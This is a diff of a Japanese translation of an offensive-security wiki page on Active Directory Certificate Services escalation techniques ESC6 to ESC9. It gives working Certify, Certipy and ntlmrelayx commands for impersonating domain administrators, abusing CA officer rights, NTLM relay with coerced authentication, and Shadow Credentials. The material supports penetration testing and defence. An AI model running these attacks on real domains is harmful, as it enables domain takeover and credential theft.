+- 特定のコンテナーパス`CN=Public Key Services,CN=Services,CN=Configuration,DC=<DOMAIN>,DC=<COM>`内にある、すべての子孫 AD オブジェクトまたはコンテナー。このパスには、証明書テンプレートコンテナー、認証局コンテナー、NTAuthCertificates オブジェクト、登録サービスコンテナーなどのコンテナーやオブジェクトが含まれますが、これらに限定されません。
 
-低権限の攻撃者が、これらの重要なコンポーネントのいずれかを制御できると、PKI システムのセキュリティが侵害される可能性があります。<sup>[[6]](#references)</sup>
+低い権限しか持たない攻撃者が、これらの重要なコンポーネントのいずれかを掌握すると、PKIシステムのセキュリティが損なわれる可能性があります。<sup>[[6]](#references)</sup>
 
 ## EDITF_ATTRIBUTESUBJECTALTNAME2 - ESC6
 
-### 説明
+### <span class="translation-source-anchor" id="explanation-5"></span>解説
 
-[**CQure Academy の投稿**](https://cqureacademy.com/blog/enhanced-key-usage)で扱われている内容では、Microsoft が説明する **`EDITF_ATTRIBUTESUBJECTALTNAME2`** フラグの影響にも触れています。この設定を認証局（CA）で有効にすると、Active Directory® から構成されたものを含む**あらゆる要求**で、**ユーザー定義の値**を**サブジェクト代替名**に含めることができます。そのため、攻撃者はドメインの**認証**に使用できるよう設定された**任意のテンプレート**を通じて登録できます。具体的には、標準の User テンプレートのように、**非特権**ユーザーによる登録が許可されているテンプレートが該当します。その結果、攻撃者は証明書を取得し、ドメイン管理者またはドメイン内の**その他の有効なエンティティ**として認証できます。<sup>[[9]](#references)</sup>
+[**CQure Academyの投稿**](https://cqureacademy.com/blog/enhanced-key-usage)で取り上げられているテーマでは、Microsoftが概説しているように、**`EDITF_ATTRIBUTESUBJECTALTNAME2`** フラグの影響についても触れています。この設定を認証局（CA）で有効にすると、Active Directory®から生成されたものを含む**あらゆる要求**の**サブジェクト代替名**に、**ユーザー定義の値**を含めることができます。その結果、**侵入者**は、ドメイン**認証**用に構成された**任意のテンプレート**を通じて証明書を登録できます。具体的には、標準のUserテンプレートのように、**権限のない**ユーザーによる登録を許可しているテンプレートが該当します。その結果、証明書を取得し、侵入者がドメイン管理者、またはドメイン内の**その他の任意のアクティブなアカウント**として認証できるようになります。<sup>[[9]](#references)</sup>
 
-**注**: `certreq.exe` の `-attrib "SAN:"` 引数（「Name Value Pairs」と呼ばれます）を使って、証明書署名要求（CSR）に**代替名**を追加する方法は、ESC1 における SAN の悪用方法とは**異なります**。ここでの違いは、**アカウント情報を証明書属性に格納する**点にあります。ESC1 では、証明書拡張に格納されます。
+**注**：`certreq.exe`の`-attrib "SAN:"`引数（「Name Value Pairs」と呼ばれます）を使って、証明書署名要求（CSR）に**代替名**を追加する方法は、ESC1でのSAN悪用手法とは**異なります**。ここでの違いは、**アカウント情報がどのように格納されるか**にあります。拡張機能ではなく、証明書属性に格納されます。
 
-### 悪用
+### <span class="translation-source-anchor" id="abuse-3"></span>悪用
 
-設定が有効になっているかどうかを確認するには、次の `certutil.exe` コマンドを使用できます。
+この設定が有効かどうかを確認するには、`certutil.exe`を使って次のコマンドを実行できます。
 
 ```bash
 certutil -config "CA_HOST\CA_NAME" -getreg "policy\EditFlags"
 ```
 
-この操作は基本的に **remote registry access** を利用するため、別の方法としては次のようなものが考えられます:
+この操作では基本的に**リモートレジストリアクセス**を使用するため、別の方法として次の手順もあります。
 
 ```bash
 reg.exe query \\<CA_SERVER>\HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\CertSvc\Configuration\<CA_NAME>\PolicyModules\CertificateAuthority_MicrosoftDefault.Policy\ /v EditFlags
 ```
 
-[**Certify**](https://github.com/GhostPack/Certify)や[**Certipy**](https://github.com/ly4k/Certipy)などのツールは、この設定ミスを検出して悪用できます:<sup>[[4]](#references)</sup>
+[**Certify**](https://github.com/GhostPack/Certify)や[**Certipy**](https://github.com/ly4k/Certipy)などのツールは、この設定ミスを検出して悪用できます。<sup>[[4]](#references)</sup>
 
 ```bash
 # Detect vulnerabilities, including this one
@@ -268,45 +268,45 @@ Certify.exe request /ca:dc.domain.local\theshire-DC-CA /template:User /altname:l
 certipy req -username john@corp.local -password Passw0rd -ca corp-DC-CA -target ca.corp.local -template User -upn administrator@corp.local
 ```
 
-これらの設定を変更するには、**ドメイン管理者**権限または同等の権限があれば、任意のワークステーションから次のコマンドを実行できます。
+**ドメイン管理者**権限または同等の権限を持っている場合、任意のワークステーションから次のコマンドを実行して設定を変更できます。
 
 ```bash
 certutil -config "CA_HOST\CA_NAME" -setreg policy\EditFlags +EDITF_ATTRIBUTESUBJECTALTNAME2
 ```
 
-環境でこの設定を無効にするには、次のコマンドでフラグを削除できます。
+環境でこの設定を無効にするには、次のコマンドでフラグを削除します。
 
 ```bash
 certutil -config "CA_HOST\CA_NAME" -setreg policy\EditFlags -EDITF_ATTRIBUTESUBJECTALTNAME2
 ```
 
 > [!WARNING]
-> 2022年5月のセキュリティ更新プログラム適用後に新しく発行された**証明書**には、**要求者の`objectSid`プロパティ**を含む**セキュリティ拡張**が追加されます。ESC1では、このSIDは指定されたSANから導出されます。一方、**ESC6**では、SIDはSANではなく**要求者の`objectSid`**を反映します。\
-> ESC6を悪用するには、システムがESC10（弱い証明書マッピング）の影響を受けることが不可欠です。ESC10では、新しいセキュリティ拡張よりも**SANが優先されます**。
+> 2022年5月のセキュリティ更新プログラム以降に新しく発行される**証明書**には、**要求者の`objectSid`プロパティ**を含む**セキュリティ拡張機能**が追加されます。ESC1では、このSIDは指定されたSANから導出されます。一方、**ESC6**では、SIDはSANではなく、**要求者の`objectSid`** と一致します。\
+> ESC6を悪用するには、システムがESC10（弱い証明書マッピング）の影響を受けやすく、**新しいセキュリティ拡張機能よりSANが優先される**必要があります。
 
-## 脆弱な証明機関のアクセス制御 - ESC7
+## <span class="translation-source-anchor" id="vulnerable-certificate-authority-access-control---esc7"></span>脆弱な認証局アクセス制御 - ESC7
 
-### Attack 1
+### <span class="translation-source-anchor" id="attack-1"></span>攻撃1
 
-#### 説明
+#### <span class="translation-source-anchor" id="explanation-6"></span>解説
 
-証明機関のアクセス制御は、CAの操作を制御する一連のアクセス許可によって維持されます。これらのアクセス許可は、`certsrv.msc`にアクセスし、CAを右クリックして［プロパティ］を選択し、［セキュリティ］タブを開くと確認できます。また、次のようなコマンドを使用してPSPKIモジュールでアクセス許可を列挙することもできます。
+認証局のアクセス制御は、CAの操作を管理する一連の権限によって維持されます。これらの権限は、`certsrv.msc`を開き、CAを右クリックして［プロパティ］を選択し、［セキュリティ］タブに移動すると確認できます。また、PSPKIモジュールを使い、次のようなコマンドで権限を列挙できます。
 
 ```bash
 Get-CertificationAuthority -ComputerName dc.domain.local | Get-CertificationAuthorityAcl | select -expand Access
 ```
 
-これは、主な権限である **`ManageCA`** と **`ManageCertificates`** が、それぞれ「CA administrator」と「Certificate Manager」の役割に対応することを示しています。<sup>[[6]](#references)</sup>
+これにより、主要な権限である **`ManageCA`** と **`ManageCertificates`** について、それぞれ「CA管理者」と「証明書マネージャー」の役割との対応関係が分かります。<sup>[[6]](#references)</sup>
 
-#### Abuse
+#### <span class="translation-source-anchor" id="abuse-4"></span>悪用
 
-証明機関に対する **`ManageCA`** 権限があれば、PSPKIを使用してリモートから設定を操作できます。これには、**`EDITF_ATTRIBUTESUBJECTALTNAME2`** フラグを有効にして、任意のテンプレートでSANの指定を許可することが含まれます。これはdomain escalationにおける重要な要素です。
+証明機関で **`ManageCA`** 権限を持つと、主体はPSPKIを使用してリモートから設定を操作できます。これには、任意のテンプレートでSANの指定を許可する **`EDITF_ATTRIBUTESUBJECTALTNAME2`** フラグの切り替えも含まれ、これはドメイン昇格の重要な要素です。
 
-PSPKIの **Enable-PolicyModuleFlag** cmdletを使用すると、このプロセスを簡略化でき、GUIを直接操作せずに変更を加えられます。
+PSPKIの**Enable-PolicyModuleFlag**コマンドレットを使えばこのプロセスを簡略化でき、GUIを直接操作せずに変更できます。
 
-**`ManageCertificates`** 権限があれば、保留中のリクエストを承認でき、「CA certificate manager approval」という保護策を事実上回避できます。
+**`ManageCertificates`** 権限を持つと、保留中の要求を承認でき、「CA証明書マネージャーの承認」という保護機能を事実上回避できます。
 
-**Certify** と **PSPKI** のモジュールを組み合わせて、証明書のリクエスト、承認、ダウンロードを行えます。
+**Certify**と**PSPKI**のモジュールを組み合わせて、証明書の要求、承認、ダウンロードを行えます：
 
 ```bash
 # Request a certificate that will require an approval
@@ -324,26 +324,26 @@ Get-CertificationAuthority -ComputerName dc.domain.local | Get-PendingRequest -R
 Certify.exe download /ca:dc.domain.local\theshire-DC-CA /id:336
 ```
 
-### Attack 2
+### <span class="translation-source-anchor" id="attack-2"></span>攻撃2
 
-#### Explanation
+#### <span class="translation-source-anchor" id="explanation-7"></span>解説
 
 > [!WARNING]
-> **前の攻撃**では、**`Manage CA`** 権限を使用して **EDITF_ATTRIBUTESUBJECTALTNAME2** フラグを**有効化**し、**ESC6 attack**を実行しましたが、CA サービス（`CertSvc`）を再起動するまでは効果がありません。ユーザーが `Manage CA` アクセス権を持つ場合、そのユーザーは**サービスを再起動する**ことも許可されています。ただし、**リモートからサービスを再起動できるという意味ではありません**。さらに、2022年5月のセキュリティ更新プログラムにより、パッチ適用済みの環境の多くでは、ESC6 は**そのままでは機能しない可能性があります**。
+>  **前述の攻撃**では、**`Manage CA`** 権限を使用して**EDITF_ATTRIBUTESUBJECTALTNAME2**フラグを**有効化**し、**ESC6攻撃**を実行しました。ただし、CAサービス（`CertSvc`）を再起動するまでは効果がありません。ユーザーが`Manage CA`アクセス権を持つ場合、そのユーザーは**サービスを再起動する**ことも許可されています。しかし、**そのユーザーがサービスをリモートから再起動できるという意味ではありません**。さらに、2022年5月のセキュリティ更新プログラムのため、ほとんどのパッチ適用済み環境では**ESC6がそのままでは機能しない可能性があります**。
 
 そのため、ここでは別の攻撃を紹介します。
 
-前提条件：
+Perquisites:
 
-- **`ManageCA` 権限のみ**
+- **`ManageCA`権限のみ**
 - **`Manage Certificates`** 権限（**`ManageCA`** から付与可能）
 - 証明書テンプレート **`SubCA`** が**有効**になっていること（**`ManageCA`** から有効化可能）
 
-この手法は、`Manage CA` _および_ `Manage Certificates` アクセス権を持つユーザーは、失敗した証明書要求を**発行できる**という事実を利用します。**`SubCA`** 証明書テンプレートは **ESC1 に脆弱**ですが、テンプレートに登録できるのは**管理者のみ**です。したがって、**ユーザー**は **`SubCA`** への登録を**要求**できます。この要求は**拒否されます**が、その後、管理者によって発行されます。<sup>[[6]](#references)</sup>
+この手法は、`Manage CA` _および_ `Manage Certificates` のアクセス権を持つユーザーが**失敗した証明書要求を発行できる**という事実を利用します。**`SubCA`** 証明書テンプレートは**ESC1に対して脆弱**ですが、テンプレートへの登録が可能なのは**管理者のみ**です。したがって、**ユーザー**は **`SubCA`** への登録を**要求**できますが、その要求は**拒否**されます。しかし、その後、マネージャーによって**発行されます**。<sup>[[6]](#references)</sup>
 
-#### Abuse
+#### <span class="translation-source-anchor" id="abuse-5"></span>悪用
 
-新しいオフィサーとして自分のユーザーを追加することで、**自分に `Manage Certificates`** アクセス権を付与できます。
+ユーザーを新しいオフィサーとして追加することで、自分に **`Manage Certificates`アクセス権を付与**できます。
 
 ```bash
 certipy ca -ca 'corp-DC-CA' -add-officer john -username john@corp.local -password Passw0rd
@@ -352,7 +352,7 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Successfully added officer 'John' on 'corp-DC-CA'
 ```
 
-**`SubCA`** テンプレートは、`-enable-template` パラメーターを指定して CA で有効化できます。デフォルトでは、`SubCA` テンプレートは有効になっています。
+**`SubCA`** テンプレートは、`-enable-template`パラメーターを使って**CAで有効化**できます。既定では`SubCA`テンプレートは有効になっています。
 
 ```bash
 # List templates
@@ -366,9 +366,9 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Successfully enabled 'SubCA' on 'corp-DC-CA'
 ```
 
-この攻撃に必要な前提条件を満たしていれば、まず **`SubCA` テンプレートに基づく証明書を要求**できます。
+この攻撃の前提条件を満たしている場合、まず **`SubCA`テンプレートに基づく証明書を要求**します。
 
-この要求は拒否され**ます**が、秘密鍵を保存し、リクエスト ID を控えておきます。
+**この要求は拒否されます**が、秘密鍵を保存し、要求 ID を控えておきます。
 
 ```bash
 certipy req -username john@corp.local -password Passw0rd -ca corp-DC-CA -target ca.corp.local -template SubCA -upn administrator@corp.local
@@ -382,7 +382,7 @@ Would you like to save the private key? (y/N) y
 [-] Failed to request certificate
 ```
 
-**`Manage CA` と `Manage Certificates`** の権限があれば、`ca` コマンドと `-issue-request <request ID>` パラメーターを使って、発行に失敗した証明書リクエストを発行できます。
+**`Manage CA`と`Manage Certificates`** の権限があれば、`ca`コマンドと`-issue-request <request ID>`パラメーターを使って、**失敗した証明書要求を発行**できます。
 
 ```bash
 certipy ca -ca 'corp-DC-CA' -issue-request 785 -username john@corp.local -password Passw0rd
@@ -391,7 +391,7 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Successfully issued certificate
 ```
 
-そして最後に、`req`コマンドと`-retrieve <request ID>`パラメーターを使って、**発行された証明書を取得**できます。
+最後に、`req`コマンドと`-retrieve <request ID>`パラメーターを使って、**発行された証明書を取得**します。
 
 ```bash
 certipy req -username john@corp.local -password Passw0rd -ca corp-DC-CA -target ca.corp.local -retrieve 785
@@ -405,77 +405,77 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Saved certificate and private key to 'administrator.pfx'
 ```
 
-### 攻撃 3 – Manage Certificates の Extension Abuse（SetExtension）
+### <span class="translation-source-anchor" id="attack-3--manage-certificates-extension-abuse-setextension"></span>攻撃 3 – Manage Certificates の拡張機能の悪用（SetExtension）
 
-#### 説明
+#### <span class="translation-source-anchor" id="explanation-8"></span>解説
 
-従来の ESC7 abuse（EDITF 属性の有効化や、保留中のリクエストの承認）に加えて、**Certify 2.0** により、Enterprise CA の *Manage Certificates*（別名 **Certificate Manager / Officer**）ロールだけで実行できる、まったく新しい手法が明らかになりました。<sup>[[3]](#references)</sup>
+従来型の ESC7 の悪用（EDITF 属性の有効化や保留中の要求の承認）に加えて、**Certify 2.0**により、Enterprise CA 上の*Manage Certificates*（別名**Certificate Manager / Officer**）ロールだけで実行できる、まったく新しい手法が明らかになりました。<sup>[[3]](#references)</sup>
 
-`ICertAdmin::SetExtension` RPC メソッドは、*Manage Certificates* を持つすべてのプリンシパルが実行できます。このメソッドは従来、正規の CA が**保留中**のリクエストの extension を更新するために使用していましたが、攻撃者はこれを悪用して、承認待ちのリクエストに**デフォルト以外の certificate extension**（たとえば、`1.1.1.1` のようなカスタム *Certificate Issuance Policy* OID）を追加できます。
+`ICertAdmin::SetExtension` RPC メソッドは、*Manage Certificates*を持つ任意のプリンシパルが実行できます。このメソッドは従来、正規の CA が**保留中の**要求の拡張機能を更新するために使用していましたが、攻撃者はこれを悪用し、承認待ちの要求に**既定以外の証明書拡張機能を追加**できます（たとえば、`1.1.1.1`のようなカスタムの Certificate Issuance Policy OID）。
 
-対象の template にその extension の**デフォルト値が定義されていない**ため、リクエストが最終的に発行されても、CA は攻撃者が設定した値を上書きしません。そのため、発行される証明書には攻撃者が選んだ extension が含まれ、次のような結果につながる可能性があります。
+対象のテンプレートでその拡張機能の**既定値が定義されていない**ため、最終的に要求が発行されても、CA は攻撃者が指定した値で上書きしません。そのため、発行された証明書には攻撃者が選んだ拡張機能が含まれ、次のような悪用が可能です。
 
-* 他の脆弱な template の Application / Issuance Policy 要件を満たし、権限昇格につながる。
-* EKU や policy を追加し、サードパーティーシステムで証明書に予期しない信頼を与える。
+* 他の脆弱なテンプレートの Application / Issuance Policy 要件を満たす（権限昇格につながる）。
+* 証明書に追加の EKU やポリシーを注入し、サードパーティーシステムで想定外の信頼を得る。
 
-つまり、以前は ESC7 の「権限の弱い方」と考えられていた *Manage Certificates* を、CA の設定を変更したり、より強い権限が必要な *Manage CA* を取得したりせずに、完全な権限昇格や長期的な永続化に利用できるようになりました。
+つまり、以前は ESC7 の「権限が弱い」側と見なされていた*Manage Certificates*を、CA の設定を変更したり、より制限の厳しい*Manage CA*権限を必要としたりすることなく、完全な権限昇格や長期的な永続化に利用できるようになりました。
 
-#### Certify 2.0 でこの手法を悪用する
+#### <span class="translation-source-anchor" id="abusing-the-primitive-with-certify-20"></span>Certify 2.0 でこの手法を悪用する
 
-1. **保留中になる証明書リクエストを送信します。** manager approval が必要な template を使えば、リクエストを保留状態にできます。
+1. ***保留中*の状態になる証明書要求を送信します。** マネージャーの承認を必要とするテンプレートを使えば、この状態にできます。
    ```powershell
    Certify.exe request --ca SERVER\\CA-NAME --template SecureUser --subject "CN=User" --manager-approval
    # Take note of the returned Request ID
    ```
 
-2. **新しい `manage-ca` コマンドを使って保留中の要求にカスタム拡張を追加する**:
+2. 新しい`manage-ca`コマンドを使って、**保留中の要求にカスタム拡張機能を追加**します。
    ```powershell
    Certify.exe manage-ca --ca SERVER\\CA-NAME \
                      --request-id 1337 \
                      --set-extension "1.1.1.1=DER,10,01 01 00 00"  # fake issuance-policy OID
    ```
-   *テンプレートで *Certificate Issuance Policies* 拡張がすでに定義されていない場合、上記の値は発行後も保持されます。*
+   テンプレートに Certificate Issuance Policies 拡張機能があらかじめ定義されていない場合、上記の値は発行後も保持されます。
 
-3. **リクエストを発行する**（自分のロールに *Manage Certificates* の承認権限もある場合）か、オペレーターが承認するまで待ちます。発行されたら、証明書をダウンロードします。
+3. **要求を発行**します（自分のロールに*Manage Certificates*の承認権限もある場合）。または、オペレーターによる承認を待ちます。発行されたら、証明書をダウンロードします。
    ```powershell
    Certify.exe request-download --ca SERVER\\CA-NAME --id 1337
    ```
 
-4. その結果、証明書に悪意のある issuance-policy OID が含まれるようになり、後続の攻撃（例：ESC13、ドメイン権限昇格など）に使用できます。
+4. これにより、発行された証明書には悪意のある Issuance Policy OID が含まれ、後続の攻撃（例：ESC13、ドメインの権限昇格など）に利用できます。
 
-> NOTE: Certipy ≥ 4.7 では、`ca` コマンドと `-set-extension` パラメーターを使って同じ攻撃を実行できます。
+> 注：同じ攻撃は、`ca`コマンドと`-set-extension`パラメーターを使って、Certipy ≥ 4.7 でも実行できます。
 
-## NTLM Relay to AD CS HTTP Endpoints – ESC8
+## <span class="translation-source-anchor" id="ntlm-relay-to-ad-cs-http-endpoints--esc8"></span>AD CS HTTP エンドポイントへの NTLM リレー – ESC8
 
-### 説明
+### <span class="translation-source-anchor" id="explanation-9"></span>解説
 
 > [!TIP]
-> **AD CS がインストールされている**環境に、脆弱な**Web enrollment endpoint**が存在し、さらに**ドメインコンピューターによる enrollment と client authentication を許可する証明書テンプレート**（デフォルトの**`Machine`**テンプレートなど）が少なくとも1つ公開されている場合、spooler service が稼働している**任意のコンピューターを攻撃者が侵害できる**ようになります！
+> **AD CS がインストールされている**環境で、**脆弱な Web 登録エンドポイント**が存在し、**ドメイン コンピューターの登録とクライアント認証**を許可する**証明書テンプレートが少なくとも 1 つ公開されている**場合（既定の **`Machine`** テンプレートなど）、**スプーラーサービスが稼働しているコンピューターは、どれでも攻撃者に侵害される可能性があります**!
 
-AD CS は、管理者が追加でインストールできるサーバーロールを通じて、HTTP ベースの enrollment 方法を複数提供しています。こうした HTTP ベースの証明書 enrollment インターフェースは、**NTLM relay attacks** の影響を受けます。攻撃者は、**侵害したマシンから、受信 NTLM で認証する任意の AD アカウントになりすますことができます**。被害アカウントになりすましている間に、攻撃者はこれらの Web インターフェースにアクセスし、`User` または `Machine` 証明書テンプレートを使って client authentication 証明書を**要求できます**。
+AD CSでは、管理者がインストールできる追加のサーバー役割によって提供される、複数の**HTTPベースの登録方法**がサポートされています。HTTPベースの証明書登録用インターフェイスは、**NTLMリレー攻撃**に対して脆弱です。攻撃者は、**侵害したマシンから、受信NTLM認証を行う任意のADアカウントになりすます**ことができます。被害者アカウントになりすました状態で、攻撃者はこれらのWebインターフェイスにアクセスし、**`User`または`Machine`証明書テンプレートを使用してクライアント認証証明書を要求**できます。
 
-- **Web enrollment interface**（`http://<caserver>/certsrv/` で利用できる旧式の ASP アプリケーション）は、デフォルトで HTTP のみを使用するため、NTLM relay attacks に対する保護がありません。さらに、Authorization HTTP header で NTLM 認証のみを明示的に許可しているため、Kerberos などのより安全な認証方法は使用できません。
-- **Certificate Enrollment Service**（CES）、**Certificate Enrollment Policy**（CEP）Web Service、および **Network Device Enrollment Service**（NDES）は、デフォルトで Authorization HTTP header を介した negotiate 認証をサポートしています。Negotiate 認証は Kerberos と **NTLM の両方をサポート**するため、攻撃者は relay attacks 中に認証を **NTLM にダウングレード**できます。これらの Web サービスはデフォルトで HTTPS を有効にしていますが、HTTPS だけでは**NTLM relay attacks を防げません**。HTTPS サービスで NTLM relay attacks を防ぐには、HTTPS と channel binding を組み合わせる必要があります。しかし残念ながら、AD CS は channel binding に必要な Extended Protection for Authentication を IIS で有効にしません。<sup>[[6]](#references)</sup>
+- **Web登録インターフェイス**（`http://<caserver>/certsrv/`で利用できる旧式のASPアプリケーション）は、既定でHTTPのみを使用するため、NTLMリレー攻撃を防ぐことができません。さらに、Authorization HTTPヘッダーを介したNTLM認証のみを明示的に許可しているため、Kerberosなどのより安全な認証方式は利用できません。
+- **Certificate Enrollment Service**（CES）、**Certificate Enrollment Policy**（CEP）Web Service、および**Network Device Enrollment Service**（NDES）は、既定でAuthorization HTTPヘッダーを介したネゴシエート認証をサポートしています。ネゴシエート認証は、Kerberosと**NTLM**の**両方をサポートする**ため、攻撃者はリレー攻撃中に認証を**NTLMへダウングレード**できます。これらのWebサービスではHTTPSが既定で有効になっていますが、HTTPSだけでは**NTLMリレー攻撃を防ぐことはできません**。HTTPSサービスに対するNTLMリレー攻撃を防ぐには、HTTPSをチャネルバインディングと組み合わせる必要があります。残念ながら、AD CSはIISでチャネルバインディングに必要な認証の拡張保護を有効にしません。<sup>[[6]](#references)</sup>
 
-NTLM relay attacks でよくある**問題**は、NTLM セッションの**有効期間が短い**ことと、**NTLM signing を要求する**サービスを攻撃者が操作できないことです。
+NTLMリレー攻撃でよくある**問題**は、**NTLMセッションの有効期間が短い**ことと、攻撃者が**NTLM署名を要求する**サービスとやり取りできないことです。
 
-それでも、NTLM relay attack を悪用してユーザーの証明書を取得すれば、この制限を回避できます。セッションの有効期間は証明書の有効期間によって決まり、証明書は **NTLM signing を必須とする**サービスでも使用できます。盗んだ証明書の使用方法については、以下を参照してください。
+しかし、NTLMリレー攻撃を悪用してユーザーの証明書を取得することで、この制限を克服できます。セッションの継続時間は証明書の有効期間によって決まり、その証明書は**NTLM署名を必須とする**サービスで使用できます。盗まれた証明書の使用方法については、以下を参照してください。
 
 
 {{#ref}}
 account-persistence.md
 {{#endref}}
 
-NTLM relay attacks のもう1つの制限は、**被害アカウントが攻撃者の管理するマシンに対して認証する必要がある**ことです。攻撃者は、その認証を待つか、次の方法で認証を**強制**できます。
+NTLMリレー攻撃のもう1つの制限は、**被害者アカウントが攻撃者の管理下にあるマシンに対して認証を行う必要がある**ことです。攻撃者は待つか、認証を**強制**することができます。
 
 
 {{#ref}}
 ../printers-spooler-service-abuse.md
 {{#endref}}
 
-### **悪用**
+### <span class="translation-source-anchor" id="abuse-6"></span>**悪用**
 
-[**Certify**](https://github.com/GhostPack/Certify) の `cas` は、**有効な HTTP AD CS endpoints** を列挙します。<sup>[[4]](#references)</sup>
+[**Certify**](https://github.com/GhostPack/Certify)の`cas`は、**有効なHTTP AD CSエンドポイント**を列挙します。<sup>[[4]](#references)</sup>
 
 ```
 Certify.exe cas
@@ -483,7 +483,7 @@ Certify.exe cas
 
 <figure><img src="../../../images/image (72).png" alt=""><figcaption></figcaption></figure>
 
-`msPKI-Enrollment-Servers` プロパティは、エンタープライズ認証局（CA）が Certificate Enrollment Service（CES）のエンドポイントを保存するために使用します。これらのエンドポイントは、**Certutil.exe** を使用して解析し、一覧表示できます。
+`msPKI-Enrollment-Servers`プロパティは、エンタープライズ証明機関（CA）がCertificate Enrollment Service（CES）のエンドポイントを保存するために使用します。ツール**Certutil.exe**を使用して、これらのエンドポイントを解析し、一覧表示できます。
 
 ```
 certutil.exe -enrollmentServerURL -config DC01.DOMAIN.LOCAL\DOMAIN-CA
@@ -498,7 +498,7 @@ Get-CertificationAuthority | select Name,Enroll* | Format-List *
 
 <figure><img src="../../../images/image (940).png" alt=""><figcaption></figcaption></figure>
 
-#### Certifyの悪用
+#### <span class="translation-source-anchor" id="abuse-with-certify"></span>Certifyによる悪用
 
 ```bash
 ## In the victim machine
@@ -515,11 +515,11 @@ proxychains ntlmrelayx.py -t http://<AC Server IP>/certsrv/certfnsh.asp -smb2sup
 execute-assembly C:\SpoolSample\SpoolSample\bin\Debug\SpoolSample.exe <victim> <compromised>
 ```
 
-#### [Certipy](https://github.com/ly4k/Certipy)による悪用
+#### <span class="translation-source-anchor" id="abuse-with-certipy"></span>[Certipy](https://github.com/ly4k/Certipy)による悪用
 
-Certipyはデフォルトで、リレーされるアカウント名が`$`で終わるかどうかに応じて、`Machine`または`User`テンプレートを使用して証明書を要求します。`-template`パラメーターを使用すると、別のテンプレートを指定できます。
+Certipyは既定で、リレー対象のアカウント名が`$`で終わるかどうかに応じて、`Machine`または`User`テンプレートに基づいて証明書を要求します。別のテンプレートを指定するには、`-template`パラメーターを使用します。
 
-その後、[PetitPotam](https://github.com/ly4k/PetitPotam)のような手法を使って認証を強制できます。ドメインコントローラーを扱う場合は、`-template DomainController`を指定する必要があります。
+その後、[PetitPotam](https://github.com/ly4k/PetitPotam)のような手法を使って認証を強制できます。ドメインコントローラーを対象とする場合は、`-template DomainController`を指定する必要があります。
 
 ```bash
 certipy relay -ca ca.corp.local
@@ -534,159 +534,159 @@ Certipy v4.0.0 - by Oliver Lyak (ly4k)
 [*] Exiting...
 ```
 
-## No Security Extension - ESC9 <a href="#id-5485" id="id-5485"></a>
+## <span class="translation-source-anchor" id="no-security-extension---esc9"></span>セキュリティ拡張なし - ESC9 <a href="#id-5485" id="id-5485"></a>
 
-### 説明
+### <span class="translation-source-anchor" id="explanation-10"></span>解説
 
-**`CT_FLAG_NO_SECURITY_EXTENSION`** (`0x80000`) は **`msPKI-Enrollment-Flag`** の値で、ESC9 と呼ばれます。この値を設定すると、証明書から `szOID_NTDS_CA_SECURITY_EXT` SID 拡張が省略されます。以前の ESC9 の例は、KDC の互換動作（`StrongCertificateBindingEnforcement=1`）または別の弱い Schannel マッピング経路に依存しています。値 `1` は**過去の互換性設定**であり、現在のデフォルトではありません。Microsoft によると、KDC の上書き設定は 2025 年 9 月 9 日の Windows セキュリティ更新プログラムをもってサポートされなくなりました。古い手順を適用する前に、対象の実際の更新状況と認証エンドポイントを確認してください。<sup>[[7]](#references)</sup> [Microsoft のロールアウトガイダンス](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers)を参照してください。
+**`CT_FLAG_NO_SECURITY_EXTENSION`**（`0x80000`）は、**`msPKI-Enrollment-Flag`** の値で、ESC9として知られています。この値を設定すると、証明書から`szOID_NTDS_CA_SECURITY_EXT` SID拡張が省略されます。古いESC9の例は、KDCの互換動作（`StrongCertificateBindingEnforcement=1`）または別個の、弱いSchannelマッピング経路に依存しています。値`1`は**過去の互換性設定**であり、現在の既定値ではありません。Microsoftによると、2025年9月9日のWindowsセキュリティ更新プログラム以降、KDCのオーバーライドはサポートされなくなりました。古い手順を適用する前に、対象の実際の更新状況と認証エンドポイントを確認してください。<sup>[[7]](#references)</sup>参照：[Microsoftの展開ガイダンス](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers)。
 
-このフラグの設定が重要になる条件は次のとおりです。
+このフラグの設定が重要となる条件は、次のとおりです。
 
-- 古い互換性のある KDC では、有効な証明書バインドポリシーでマッピングが許可されていること。あるいは、Schannel エンドポイントで `CertificateMappingMethods` のビット `0x4` を使った UPN マッピングが個別に有効になっていること。
-- 証明書の `msPKI-Enrollment-Flag` 設定で、`CT_FLAG_NO_SECURITY_EXTENSION` フラグが指定されていること。
-- 証明書でクライアント認証 EKU が指定されていること。
-- 別のアカウントを侵害する対象となるアカウントに対して `GenericWrite` 権限を持っていること。
+- 古く、互換性のあるKDCでは、有効な証明書バインドポリシーによってマッピングが許可されていること。または、Schannelエンドポイントで`CertificateMappingMethods`のビット`0x4`を有効にして、UPNマッピングを別途許可していること。
+- 証明書の`msPKI-Enrollment-Flag`設定で、`CT_FLAG_NO_SECURITY_EXTENSION`フラグが指定されていること。
+- 証明書にクライアント認証EKUが指定されていること。
+- 侵害対象となる別のアカウントに対する`GenericWrite`権限があること。
 
-### 悪用シナリオ
+### <span class="translation-source-anchor" id="abuse-scenario"></span>悪用シナリオ
 
-`John@corp.local` が `Jane@corp.local` に対する `GenericWrite` 権限を持ち、`Administrator@corp.local` の侵害を目指しているとします。`Jane@corp.local` が登録を許可されている `ESC9` 証明書テンプレートでは、`msPKI-Enrollment-Flag` 設定に `CT_FLAG_NO_SECURITY_EXTENSION` フラグが設定されています。
+`John@corp.local`が`Jane@corp.local`に対する`GenericWrite`権限を持ち、`Administrator@corp.local`の侵害を目指しているとします。`Jane@corp.local`が登録を許可されている`ESC9`証明書テンプレートでは、`msPKI-Enrollment-Flag`設定に`CT_FLAG_NO_SECURITY_EXTENSION`フラグが指定されています。
 
-まず、`John` の `GenericWrite` 権限を利用して Shadow Credentials を使い、`Jane` のハッシュを取得します。
+まず、`John`の`GenericWrite`権限を利用し、Shadow Credentialsで`Jane`のハッシュを取得します。
 
 ```bash
 certipy shadow auto -username John@corp.local -password Passw0rd! -account Jane
 ```
 
-その後、`Jane` の `userPrincipalName` が `Administrator` に変更されます。意図的に `@corp.local` のドメイン部分を省略しています。
